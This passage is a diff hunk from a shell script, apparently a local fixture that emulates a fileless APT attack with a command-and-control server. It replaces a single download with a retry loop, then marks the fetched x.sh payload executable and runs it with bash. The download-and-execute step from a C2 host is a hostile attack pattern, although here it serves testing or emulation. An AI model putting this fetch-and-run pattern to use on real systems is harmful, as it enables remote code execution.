@@ -57,8 +57,16 @@ with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
 PY
 C2_PID=$!
 
-sleep 1
-curl --noproxy '*' -fsS "http://$C2:$HTTP_PORT/x.sh" -o "$PAYLOAD"
+for _ in $(seq 1 50); do
+  if curl --noproxy '*' -fsS "http://$C2:$HTTP_PORT/x.sh" -o "$PAYLOAD"; then
+    break
+  fi
+  sleep 0.2
+done
+if [[ ! -s "$PAYLOAD" ]]; then
+  echo "[apt-fileless-c2-local] payload download failed (local C2 fixture not ready)" >&2
+  exit 1
+fi
 chmod +x "$PAYLOAD"
 bash "$PAYLOAD"
 
